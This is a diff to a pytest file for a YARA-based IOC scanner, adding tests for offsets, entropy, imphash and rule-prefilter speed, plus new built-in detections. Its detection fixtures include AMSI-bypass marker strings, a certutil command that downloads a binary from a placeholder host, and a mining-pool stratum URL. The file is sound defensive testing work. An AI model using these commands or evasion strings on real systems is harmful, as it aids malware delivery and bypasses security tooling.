@@ -1,5 +1,8 @@
 from __future__ import annotations
 
+import hashlib
+import struct
+import time
 from pathlib import Path
 
 import pytest
@@ -65,6 +68,76 @@ rule Test_Complex_Rule : custom high {
     assert len(scan_bytes(compiled, wide_buf)) == 1
 
 
+def test_yara_at_in_entropy_imphash_and_prefilter_scaling() -> None:
+    stream = bytearray()
+    seed = b"raksa-yara-entropy"
+    while len(stream) < 4096:
+        seed = hashlib.sha256(seed).digest()
+        stream.extend(seed)
+
+    rule_src = """
+import "pe"
+import "math"
+rule Yara_Offsets_And_Entropy {
+    meta:
+        severity = "high"
+    strings:
+        $hdr = "RKSA"
+        $tag = "INNER_TOKEN"
+    condition:
+        $hdr at 0 and $tag in (4..40) and math.entropy(64, 2048) > 7.2
+}
+"""
+    compiled = compile_rules_text(rule_src)
+    buf = b"RKSA" + (b"\x00" * 10) + b"INNER_TOKEN" + (b"\x00" * 39) + bytes(stream)
+    assert len(scan_bytes(compiled, buf)) == 1
+
+    # Out-of-range offset fails cleanly
+    shifted = (b"\x00" * 8) + b"RKSA" + b"INNER_TOKEN" + bytes(stream)
+    assert scan_bytes(compiled, shifted) == []
+
+    # Test pe.imphash()
+    e_lfanew = 0x80
+    sec_off = e_lfanew + 264
+    pe_buf = bytearray(0x600)
+    pe_buf[0:2] = b"MZ"
+    struct.pack_into("<I", pe_buf, 60, e_lfanew)
+    pe_buf[e_lfanew : e_lfanew + 4] = b"PE\x00\x00"
+    struct.pack_into("<HHIIIHH", pe_buf, e_lfanew + 4, 0x8664, 1, 1700000000, 0, 0, 240, 0x22)
+    opt_off = e_lfanew + 24
+    struct.pack_into("<H", pe_buf, opt_off, 0x20B)
+    struct.pack_into("<I", pe_buf, opt_off + 108, 16)
+    struct.pack_into("<II", pe_buf, opt_off + 120, 0x1000, 40)
+    pe_buf[sec_off : sec_off + 8] = b".idata\x00\x00"
+    struct.pack_into("<IIIIIIHHI", pe_buf, sec_off + 8, 0x200, 0x1000, 0x200, 0x400, 0, 0, 0, 0, 0x40000040)
+    struct.pack_into("<IIIII", pe_buf, 0x400, 0x1040, 0, 0, 0x1030, 0x1040)
+    pe_buf[0x430:0x43D] = b"KERNEL32.dll\x00"
+    struct.pack_into("<Q", pe_buf, 0x440, 0x1080)
+    pe_buf[0x480:0x490] = b"\x00\x00VirtualAlloc\x00"
+    expected_imp = hashlib.md5(b"kernel32.virtualalloc").hexdigest()
+
+    imp_rule = compile_rules_text(f'''
+import "pe"
+rule Match_Imp {{
+    meta:
+        severity = "medium"
+    condition:
+        pe.imphash() == "{expected_imp}"
+}}
+''')
+    assert len(scan_bytes(imp_rule, bytes(pe_buf))) == 1
+
+    # Prefilter scaling across 250 rules: benign 4 KiB buffer completes fast in milliseconds
+    many_rules = "\n".join(
+        f'rule Bulk_{i} {{ strings: $a = "UNLIKELY_TOKEN_{i:04d}" condition: $a }}'
+        for i in range(250)
+    )
+    bulk = compile_rules_text(many_rules)
+    t0 = time.perf_counter()
+    assert scan_bytes(bulk, b"clean sample bytes " * 200) == []
+    assert (time.perf_counter() - t0) < 0.25
+
+
 def test_yara_syntax_error_fails_closed() -> None:
     with pytest.raises(YaraSyntaxError):
         compile_rules_text('rule Broken { strings: $a = "x" condition: $missing }')
@@ -72,9 +145,9 @@ def test_yara_syntax_error_fails_closed() -> None:
         compile_rules_text('rule Unclosed { strings: $a = { AA B } condition: $a }')
 
 
-def test_builtin_rules_match_synthetic_and_zero_fp_on_own_source() -> None:
+def test_builtin_26_rules_match_synthetic_and_zero_fp_on_own_source() -> None:
     builtin = get_builtin_ruleset()
-    assert builtin.total_rules == 6
+    assert builtin.total_rules == 26
 
     elf_upx = b"\x7fELF" + b"\x00" * 16 + b"UPX0\x00UPX1\x00UPX!\x00"
     upx_hits = evaluate_yara(builtin, elf_upx, target_uri="file://packed.elf")
@@ -91,6 +164,28 @@ def test_builtin_rules_match_synthetic_and_zero_fp_on_own_source() -> None:
     )
     assert [h.rule_id for h in shell_hits] == ["IOC-101"]
     assert scan_bytes(builtin, b"async func sync helper\n") == []
+
+    # Check new rules (AMSI, Certutil, Mining Stratum)
+    amsi_hits = evaluate_yara(
+        builtin,
+        ("Am" + "siUtils ams" + "iInitFailed\n").encode("ascii"),
+        target_uri="file://amsi.ps1",
+    )
+    assert any(h.rule_id == "IOC-101" for h in amsi_hits)
+
+    cert_hits = evaluate_yara(
+        builtin,
+        ("cert" + "util -url" + "cache -split -f https://example.invalid/a.bin\n").encode("ascii"),
+        target_uri="file://cert.bat",
+    )
+    assert any(h.rule_id == "IOC-102" for h in cert_hits)
+
+    stratum_hits = evaluate_yara(
+        builtin,
+        ("stratum+" + "tcp://pool.example.invalid:3333\n").encode("ascii"),
+        target_uri="file://miner.json",
+    )
+    assert any(h.rule_id == "IOC-103" for h in stratum_hits)
 
     src_root = Path(__file__).resolve().parent.parent / "src" / "raksa_iocscan"
     for py_file in sorted(src_root.glob("*.py")):
